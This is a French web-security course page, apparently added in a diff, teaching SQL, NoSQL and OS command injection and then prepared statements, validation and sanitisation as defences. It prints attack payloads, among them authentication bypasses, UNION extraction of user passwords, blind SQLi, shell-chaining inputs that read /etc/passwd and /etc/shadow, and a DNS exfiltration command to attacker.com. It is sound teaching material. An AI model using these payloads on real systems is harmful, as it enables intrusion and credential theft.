@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>S02 — Injection SQL & NoSQL | Formation Sécurité Web</title>
+  <link rel="stylesheet" href="../shared.css">
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S02 — Injection SQL, NoSQL & Command</span>
+  <a class="back-link" href="../index.html">← Modules</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">S02 — Injection</div>
+    <a href="#s1" class="nav-link">1. Comprendre l'injection</a>
+    <a href="#s2" class="nav-link">2. SQL Injection</a>
+    <a href="#s3" class="nav-link">3. NoSQL Injection</a>
+    <a href="#s4" class="nav-link">4. Command Injection</a>
+    <a href="#s5" class="nav-link">5. Prévention & défenses</a>
+    <a href="exercices.html" class="nav-link" style="margin-top:1rem;color:var(--sec)">→ Exercices</a>
+    <a href="mini-projet/index.html" class="nav-link" style="color:var(--yellow)">→ Mini-projet</a>
+    <a href="../quiz/quiz.html?module=S02" class="nav-link" style="color:var(--purple)">→ QCM S02</a>
+  </nav>
+  <main class="content">
+
+    <section id="s1" class="section reveal">
+      <div style="font-size:0.72rem;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:var(--sec);margin-bottom:0.5rem">MODULE S02</div>
+      <h1>Injection — SQL, NoSQL & Command</h1>
+      <p>L'injection (A03 OWASP) est l'une des vulnérabilités les plus anciennes et les plus exploitées. Elle survient quand des données non fiables sont envoyées à un interpréteur sans validation ni échappement.</p>
+
+      <h2>1. Principe général d'une injection</h2>
+      <p>Une injection se produit lorsque le code et les données ne sont pas clairement séparés. L'attaquant injecte du code dans des données que l'application traite comme des instructions.</p>
+
+      <pre><code><span class="cm">// Application vulnérable — concaténation directe</span>
+<span class="kw">const</span> query = <span class="str">"SELECT * FROM users WHERE email = '"</span> + userInput + <span class="str">"'"</span>;
+<span class="cm">// Si userInput = "' OR 1=1 --"</span>
+<span class="cm">// La requête devient : SELECT * FROM users WHERE email = '' OR 1=1 --'</span>
+<span class="cm">// → Retourne TOUS les utilisateurs !</span></code></pre>
+
+      <div class="warn">
+        <strong>⚠️ A03 OWASP 2021 :</strong> L'injection couvre SQL, NoSQL, OS commands, LDAP, XPath, templates, et plus encore. C'est la 3ème vulnérabilité la plus répandue en 2021 (était N°1 en 2017).
+      </div>
+
+      <h3>Types d'injections</h3>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:0.7rem;margin-top:0.8rem">
+        <div class="card" style="gap:0.4rem">
+          <div style="font-weight:700;font-size:0.85rem;color:var(--sec)">SQLi In-Band</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Le résultat est directement visible dans la réponse HTTP. Error-based ou Union-based.</div>
+        </div>
+        <div class="card" style="gap:0.4rem">
+          <div style="font-weight:700;font-size:0.85rem;color:var(--yellow)">SQLi Blind</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Aucun résultat visible. Inférence Boolean-based ou Time-based (SLEEP).</div>
+        </div>
+        <div class="card" style="gap:0.4rem">
+          <div style="font-weight:700;font-size:0.85rem;color:var(--blue)">Out-of-Band</div>
+          <div style="font-size:0.75rem;color:var(--muted)">Les données sont exfiltrées via DNS ou HTTP vers un serveur contrôlé par l'attaquant.</div>
+        </div>
+      </div>
+    </section>
+
+    <section id="s2" class="section reveal">
+      <h2>2. SQL Injection — Techniques</h2>
+
+      <h3>Authentification bypass classique</h3>
+      <pre><code><span class="cm">-- Requête originale (vulnérable)</span>
+<span class="sql-kw">SELECT</span> * <span class="sql-kw">FROM</span> users <span class="sql-kw">WHERE</span> email = '<span class="sec-payload">[input]</span>' <span class="sql-kw">AND</span> password = '<span class="sec-payload">[input]</span>';
+
+<span class="cm">-- Payload : email = admin'--  (commente le reste)</span>
+<span class="sql-kw">SELECT</span> * <span class="sql-kw">FROM</span> users <span class="sql-kw">WHERE</span> email = '<span class="sec-danger">admin'--</span>' <span class="sql-kw">AND</span> password = 'xxx';
+<span class="cm">-- Devient : SELECT * FROM users WHERE email = 'admin';</span>
+<span class="cm">-- Le check de mot de passe est éliminé !</span></code></pre>
+
+      <h3>UNION-based — exfiltration de données</h3>
+      <pre><code><span class="cm">-- Étape 1 : trouver le nombre de colonnes</span>
+<span class="sec-payload">' ORDER BY 1--</span>  <span class="cm">→ OK</span>
+<span class="sec-payload">' ORDER BY 2--</span>  <span class="cm">→ OK</span>
+<span class="sec-payload">' ORDER BY 3--</span>  <span class="cm">→ Erreur → 2 colonnes</span>
+
+<span class="cm">-- Étape 2 : exfiltrer les tables système</span>
+<span class="sec-payload">' UNION SELECT table_name, null FROM information_schema.tables--</span>
+
+<span class="cm">-- Étape 3 : exfiltrer les données utilisateurs</span>
+<span class="sec-payload">' UNION SELECT username, password FROM users--</span></code></pre>
+
+      <h3>Boolean-based Blind SQLi</h3>
+      <pre><code><span class="cm">-- L'application retourne différents résultats selon la condition</span>
+<span class="sec-payload">?id=1 AND 1=1--</span>   <span class="cm">→ Page normale  (condition vraie)</span>
+<span class="sec-payload">?id=1 AND 1=2--</span>   <span class="cm">→ Page vide     (condition fausse)</span>
+
+<span class="cm">-- Exfiltrer caractère par caractère</span>
+<span class="sec-payload">?id=1 AND SUBSTRING(password,1,1)='a'--</span>  <span class="cm">→ Vrai ou Faux</span>
+<span class="sec-payload">?id=1 AND SUBSTRING(password,1,1)='m'--</span>  <span class="cm">→ Vrai → premier char = 'm'</span></code></pre>
+
+      <h3>Time-based Blind SQLi</h3>
+      <pre><code><span class="cm">-- Utilise SLEEP() pour inférer des informations</span>
+<span class="sec-payload">?id=1; IF(1=1, SLEEP(5), 0)--</span>         <span class="cm">→ Délai 5s (MySQL)</span>
+<span class="sec-payload">?id=1; IF(SUBSTRING(db_name(),1,1)='s', SLEEP(3), 0)--</span>
+
+<span class="cm">-- PostgreSQL</span>
+<span class="sec-payload">?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--</span></code></pre>
+
+      <div class="info">
+        <strong>💡 sqlmap :</strong> L'outil sqlmap automatise la détection et l'exploitation des SQLi. Il teste automatiquement toutes les techniques (Error, Union, Boolean, Time, Out-of-band) sur les paramètres cibles.
+      </div>
+    </section>
+
+    <section id="s3" class="section reveal">
+      <h2>3. NoSQL Injection (MongoDB)</h2>
+      <p>Les bases NoSQL ne sont pas immunisées contre les injections. MongoDB utilise des objets JSON — l'injection se fait via des opérateurs spéciaux.</p>
+
+      <h3>Bypass d'authentification MongoDB</h3>
+      <pre><code><span class="cm">// Application vulnérable (Express.js)</span>
+app.post(<span class="str">'/login'</span>, (req, res) => {
+  User.findOne({
+    username: req.body.username,
+    password: req.body.password   <span class="cm">// ← Non sanitisé !</span>
+  });
+});
+
+<span class="cm">// Payload JSON malveillant</span>
+POST /login
+{
+  <span class="str">"username"</span>: <span class="str">"admin"</span>,
+  <span class="str">"password"</span>: { <span class="str">"$gt"</span>: <span class="str">""</span> }    <span class="cm">// $gt "" → password > "" → toujours vrai !</span>
+}</code></pre>
+
+      <h3>Opérateurs MongoDB dangereux</h3>
+      <div style="overflow-x:auto">
+        <table>
+          <thead><tr><th>Opérateur</th><th>Signification</th><th>Payload d'injection</th></tr></thead>
+          <tbody>
+            <tr><td><code>$gt</code></td><td>Greater than</td><td><code>{"$gt": ""}</code> → toujours vrai</td></tr>
+            <tr><td><code>$ne</code></td><td>Not equal</td><td><code>{"$ne": "invalid"}</code> → bypass</td></tr>
+            <tr><td><code>$regex</code></td><td>Regex match</td><td><code>{"$regex": ".*"}</code> → tout match</td></tr>
+            <tr><td><code>$where</code></td><td>JS expression</td><td><code>{"$where": "sleep(5000)"}</code></td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h3>NoSQL via paramètre URL</h3>
+      <pre><code><span class="cm">// GET /users?role=user → query: {role: 'user'}</span>
+
+<span class="cm">// Injection URL : ?role[$gt]= → query: {role: {$gt: ''}}</span>
+<span class="sec-payload">GET /users?role[$ne]=admin</span>    <span class="cm">→ Tous sauf admin</span>
+<span class="sec-payload">GET /users?role[$regex]=.*</span>    <span class="cm">→ Tous les rôles</span>
+<span class="sec-payload">GET /search?name[$gt]=</span>        <span class="cm">→ Tous les noms</span></code></pre>
+    </section>
+
+    <section id="s4" class="section reveal">
+      <h2>4. Command Injection (OS)</h2>
+      <p>Si l'application exécute des commandes système en incluant des entrées utilisateur, un attaquant peut chaîner ses propres commandes.</p>
+
+      <h3>Caractères de chaînage</h3>
+      <pre><code><span class="cm">// Application vulnérable : ping outil de diagnostic</span>
+exec(<span class="str">'ping -c 1 '</span> + userInput);
+
+<span class="cm">// Payloads avec opérateurs shell</span>
+<span class="sec-payload">127.0.0.1; ls -la</span>        <span class="cm">→ ; exécute ensuite</span>
+<span class="sec-payload">127.0.0.1 && cat /etc/passwd</span>  <span class="cm">→ && si 1ère cmd réussit</span>
+<span class="sec-payload">127.0.0.1 | whoami</span>       <span class="cm">→ | pipe stdout</span>
+<span class="sec-payload">127.0.0.1 || id</span>          <span class="cm">→ || si 1ère cmd échoue</span>
+<span class="sec-payload">$(cat /etc/shadow)</span>       <span class="cm">→ $() substitution de commande</span>
+<span class="sec-payload">`id`</span>                     <span class="cm">→ backtick substitution</span></code></pre>
+
+      <h3>Blind Command Injection — détection par délai</h3>
+      <pre><code><span class="cm">// Aucun output visible → utiliser sleep ou ping vers IP controlée</span>
+<span class="sec-payload">127.0.0.1; sleep 5</span>           <span class="cm">→ Délai de 5 secondes = vulnérable</span>
+<span class="sec-payload">127.0.0.1 | ping -c 5 localhost</span>  <span class="cm">→ Délai réseau</span>
+
+<span class="cm">// Exfiltration out-of-band (DNS)</span>
+<span class="sec-payload">$(nslookup $(cat /etc/passwd | head -1).attacker.com)</span></code></pre>
+
+      <div class="danger">
+        <strong>⚠️ Environnement de lab uniquement :</strong> Ces techniques sont présentées à des fins éducatives. Tester ces payloads sur des systèmes sans autorisation explicite est illégal (article 323-1 Code Pénal).
+      </div>
+    </section>
+
+    <section id="s5" class="section reveal">
+      <h2>5. Prévention & Défenses</h2>
+
+      <h3>Requêtes paramétrées (Prepared Statements)</h3>
+      <pre><code><span class="cm">// ❌ VULNERABLE — concaténation directe</span>
+<span class="sec-danger">db.query("SELECT * FROM users WHERE id = " + userId);</span>
+
+<span class="cm">// ✅ SÉCURISÉ — paramètre lié</span>
+<span class="sec-safe">db.query("SELECT * FROM users WHERE id = ?", [userId]);</span>
+
+<span class="cm">// Exemple avec node-postgres (pg)</span>
+<span class="sec-safe">const { rows } = await pool.query(
+  'SELECT * FROM users WHERE email = $1 AND active = $2',
+  [email, true]
+);</span>
+
+<span class="cm">// Exemple avec Sequelize ORM</span>
+<span class="sec-safe">User.findOne({ where: { email: email } });  // ORM gère l'échappement</span></code></pre>
+
+      <h3>Validation et sanitisation</h3>
+      <pre><code><span class="cm">// Validation côté serveur avec Zod (Node.js)</span>
+<span class="kw">import</span> { z } from <span class="str">'zod'</span>;
+
+<span class="kw">const</span> loginSchema = z.object({
+  email: z.string().email().max(255),
+  password: z.string().min(8).max(128),
+});
+
+<span class="cm">// Validation avant toute opération DB</span>
+<span class="kw">const</span> parsed = loginSchema.safeParse(req.body);
+<span class="kw">if</span> (!parsed.success) <span class="kw">return</span> res.status(400).json(parsed.error);</code></pre>
+
+      <h3>Defense in depth — règles ORM</h3>
+      <pre><code><span class="cm">// MongoDB — sanitisation avec mongo-sanitize</span>
+<span class="sec-safe">const sanitize = require('mongo-sanitize');
+User.findOne({ username: sanitize(req.body.username) });</span>
+
+<span class="cm">// Mongoose — schéma typé (empêche $operators inattendus)</span>
+<span class="sec-safe">const userSchema = new Schema({
+  username: { type: String, required: true },
+  password: { type: String, required: true }
+});</span>
+
+<span class="cm">// Éviter les commandes OS — utiliser des bibliothèques Node.js à la place</span>
+<span class="sec-danger">exec('ping ' + host);           // ❌</span>
+<span class="sec-safe">tcpPing.ping({ host: host });   // ✅ bibliothèque dédiée</span></code></pre>
+
+      <h3>Checklist anti-injection</h3>
+      <ul>
+        <li><strong>Prepared statements</strong> pour toutes les requêtes SQL sans exception</li>
+        <li><strong>ORM/ODM</strong> avec schémas typés pour NoSQL (Mongoose, Prisma)</li>
+        <li><strong>Validation stricte</strong> côté serveur (type, format, longueur, whitelist)</li>
+        <li><strong>Principe de moindre privilège</strong> : compte DB en lecture seule si possible</li>
+        <li><strong>WAF</strong> (ModSecurity) pour détecter les payloads connus</li>
+        <li><strong>Jamais eval()</strong> ou <code>Function()</code> sur des données utilisateur</li>
+        <li><strong>Jamais exec()/system()</strong> avec des paramètres non validés</li>
+      </ul>
+
+      <div style="display:flex;gap:0.7rem;flex-wrap:wrap;margin-top:1.5rem">
+        <a href="exercices.html" class="btn btn-sec">→ Exercices</a>
+        <a href="mini-projet/index.html" class="btn btn-primary">🧪 SQL Lab</a>
+        <a href="../quiz/quiz.html?module=S02" class="btn btn-blue">📝 QCM S02</a>
+      </div>
+    </section>
+
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · S02 — Injection SQL, NoSQL & Command</footer>
+<script src="../shared.js" defer></script>
+</body>
+</html>
